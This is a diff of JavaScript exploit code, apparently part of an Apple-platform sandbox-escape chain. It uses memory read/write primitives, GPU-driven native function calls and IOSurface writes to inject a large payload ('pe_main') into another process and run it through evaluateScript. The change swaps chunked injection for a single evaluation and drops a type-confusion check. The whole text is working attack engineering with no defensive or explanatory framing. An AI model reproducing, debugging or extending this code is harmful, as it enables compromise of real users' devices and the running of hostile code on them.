@@ -8068,86 +8068,30 @@
     if (last_exit_idx !== -1) {
       full_code = full_code.substring(0, last_exit_idx) + '/* exit removed */' + full_code.substring(last_exit_idx + 9);
     }
+    // Fix JSC parser hang: replace complex webpack member expression with simple exit(0n)
+    full_code = full_code.split('libs_Chain_Native__WEBPACK_IMPORTED_MODULE_0__["default"].callSymbol("exit", 0n)').join('exit(0n)');
     LOG(`[MPD] pe_main preprocessed: ${full_code.length} chars (${(full_code.length/1024).toFixed(0)}KB)`);
 
-    // Get surface address as hex string for injection into evaluated scripts
-    let sa_hex = '0x' + surface_address.toString(16);
-    LOG(`[MPD] surface_address for injection: ${sa_hex}`);
-
-    let CFSTRINGGETLENGTH = func_resolve("CFStringGetLength");
-    function mpd_fcall_health_check() {
-      let test = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
-      if (test === 0xDEADn) {
-        setup_nativefcall_fcall();
-        let test2 = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
-        if (test2 === 0xDEADn) return false;
-      }
-      return true;
-    }
-    function eval_code_on_mpd(code_str, label, offset) {
-      let te2 = new TextEncoder();
-      let bytes = te2.encode(code_str);
-      let byteLen = BigInt(bytes.length);
-      let woff = 0;
-      if (!mpd_fcall_health_check()) {
-        LOG(`[MPD] EVAL: fcall dead, cannot eval ${label}`);
-        return false;
-      }
-      while (woff < bytes.length) {
-        let sz = BigInt(Math.min(bytes.length - woff, Number(chunk_size)));
-        for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = bytes[woff + i];
-        gpu_fcall(MEMCPY, surface_address + offset + BigInt(woff), fast_scratchpad, sz);
-        woff += Number(sz);
-      }
-      uwrite8(surface_address + offset + byteLen, 0n);
-      let remote = surface_address_remote + offset;
-      let cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, remote, byteLen, kCFStringEncodingUTF8, 0n);
-      let lenCheck = mpd_fcall(CFSTRINGGETLENGTH, cfstr);
-      if (lenCheck === 0xdeadn || lenCheck === 0n) return false;
-      mpd_evaluateScript(ctx, cfstr);
-      return true;
-    }
-
+    // Single evaluateScript — no segmentation
     let eval_base = 0x40000n;
     let chunk_size = 0x40000n;
-
-    // Split into ~50KB chunks
-    let MAX_CHUNK = 50000;
-    let all_chunks = [];
-    let pos = 0;
-    while (pos < full_code.length) {
-      let end = Math.min(pos + MAX_CHUNK, full_code.length);
-      if (end < full_code.length) {
-        let nl = full_code.lastIndexOf('\n', end);
-        if (nl > pos + MAX_CHUNK / 2) end = nl + 1;
-      }
-      all_chunks.push(full_code.substring(pos, end));
-      pos = end;
+    let te = new TextEncoder();
+    let code_bytes = te.encode(full_code);
+    let code_len = BigInt(code_bytes.length);
+    let code_offset = eval_base;
+    let write_offset = 0;
+    while (write_offset < code_bytes.length) {
+      let sz = BigInt(Math.min(code_bytes.length - write_offset, Number(chunk_size)));
+      for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = code_bytes[write_offset + i];
+      gpu_fcall(MEMCPY, surface_address + code_offset + BigInt(write_offset), fast_scratchpad, sz);
+      write_offset += Number(sz);
     }
-    LOG(`[MPD] Split into ${all_chunks.length} chunks: ${all_chunks.map(c => (c.length/1024).toFixed(0) + 'KB').join(', ')}`);
-
-    // Test if type confusion primitives work from evaluated script
-    // Set rw_array[0] = 0x41414141n, then read back from sbx1 side
-    all_chunks[0] = 'rw_array[0] = 0x4141414141414141n;\n' + all_chunks[0];
-
-    uwrite64(surface_address + 0x3F00n, 0x5354455031000000n);
-    LOG(`[MPD] Wrote STEP1 marker`);
-
-    let all_ok = true;
-    for (let i = 0; i < all_chunks.length; i++) {
-      let ok = eval_code_on_mpd(all_chunks[i], `chunk_${i}`, eval_base);
-      if (!ok) { LOG(`[MPD] EVAL: chunk_${i} FAILED`); all_ok = false; break; }
-    }
-
-    // Read back rw_array[0] from sbx1 side
-    let ra_val = rw_array[0];
-    let marker_after = uread64(surface_address + 0x3F00n);
-    LOG(`[MPD] rw_array[0]=${ra_val.hex()} (expect 0xAAAA... = type confusion OK)`);
-    LOG(`[MPD] IOSurface[0x3F00]=${marker_after.hex()} (STEP1=0x5354455031)`);
-
-    if (all_ok) {
-      LOG("[MPD] EVAL: all chunks OK — waiting for pe_main markers...");
-    }
+    uwrite8(surface_address + code_offset + code_len, 0n);
+    let remote = surface_address_remote + code_offset;
+    let cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, remote, code_len, kCFStringEncodingUTF8, 0n);
+    LOG(`[MPD] CFString: ${cfstr.hex()} len=${code_len}`);
+    mpd_evaluateScript(ctx, cfstr);
+    LOG("[MPD] pe_main eval returned — checking markers...");
 
     // Poll markers
     let poll_start = Date.now();
